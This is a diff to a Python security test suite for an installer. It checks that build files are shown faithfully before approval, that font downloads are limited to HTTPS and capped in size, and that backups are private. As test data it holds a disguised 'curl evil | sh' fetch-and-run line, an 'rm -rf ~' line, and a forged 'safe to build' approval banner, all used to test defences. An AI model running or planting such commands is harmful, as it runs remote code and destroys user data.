@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
-"""The Installer's two safety promises, tried on the functions of install.sh: a default run leaves a lock before sleep,
-and paru is built only from build files that were shown and said yes to.
+"""The Installer's safety promises, tried on the functions of install.sh: a default run leaves a lock before sleep,
+paru is built only from build files that were shown and said yes to, and what it reads and keeps stays contained.
 
     python3 -I tests/installer_security.py
 
@@ -190,6 +190,14 @@ class ParuBuildFiles(Box):
         for shown in (b"^[[2K^Mcurl evil | sh #", b"rm -rf ~", b"\\E[31m\\nname"):
             self.assertIn(shown, out)
 
+    def test_long_line_cannot_pass_for_the_installer(self):
+        # 84 characters: inside the listing's own fold of 90, wider than the plain screen's 80, which wraps it again
+        forged = b"#" * 20 + b" ====PKGBUILD-checked-by-the-installer,safe-to-build,answer-y====\n"
+        self.upstream({"PKGBUILD": self.PKGBUILD + forged})
+        rows = [r for r in self.build("n\n").decode().splitlines() if "checked-by-the-installer" in r]
+        self.assertEqual(len(rows), 1)
+        self.assertTrue(rows[0].startswith("| "), rows[0])
+
     def test_git_config_and_hooks_do_not_change_the_files(self):
         self.upstream({"PKGBUILD": self.PKGBUILD})
         hooks = self.t / "templates"
@@ -198,6 +206,44 @@ class ParuBuildFiles(Box):
         (self.t / "home/.gitconfig").write_text(f"[core]\n\thooksPath = {hooks}\n")
         self.build("y\n")
         self.assertEqual((self.t / "built/PKGBUILD").read_bytes(), self.PKGBUILD)
+
+
+class Font(Box):
+    def fake(self, name, body):
+        f = self.t / "bin" / name
+        f.write_text("#!/bin/sh\n" + body + "\n")
+        f.chmod(0o755)
+
+    def test_installed_font_is_found_in_a_long_list(self):
+        # grep -q stops reading at the match: with pipefail the writer's SIGPIPE then reads as "not installed"
+        self.fake("fc-list", 'echo "IBM 3270"\nexec seq 200000')
+        self.assertIn(b"PRESENT", self.sh("font_present && echo PRESENT || echo ABSENT"))
+
+    def test_download_is_https_only_and_bounded(self):
+        self.fake("fc-list", "exit 0")  # the machine may have the font
+        self.fake("curl", 'echo "curl $*" >>"$T/calls"; exit 1')
+        self.sh("do_font")
+        call = self.calls("curl")[0]
+        self.assertIn("--proto =https", call)
+        self.assertIn("--max-filesize 100M", call)
+
+
+class Folders(Box):
+    def test_relative_xdg_folders_count_as_unset(self):
+        out = self.sh('echo "$MANIFEST"; echo "$DATA"', XDG_STATE_HOME="rel", XDG_DATA_HOME="rel").decode().split()
+        home = self.t / "home"
+        self.assertEqual(out, [f"{home}/.local/state/sleepyshell/install/manifest.tsv", f"{home}/.local/share"])
+
+
+    def test_copies_are_for_the_user_alone(self):
+        private = self.t / "home/.config/app"
+        private.mkdir(mode=0o700)
+        (private / "conf").write_text("token")
+        self.sh('umask 022; run_steps; write_file "$HOME/.config/app/conf" '
+                '"$(python3 -I "$SRC/tools/install.py" sha "$HOME/.config/app/conf")" echo new')
+        record = self.t / "home/.local/state/sleepyshell/install"
+        self.assertEqual(len(list(record.glob("backups/*/**/app/conf"))), 1)
+        self.assertEqual(record.stat().st_mode & 0o077, 0)
 
 
 if __name__ == "__main__":
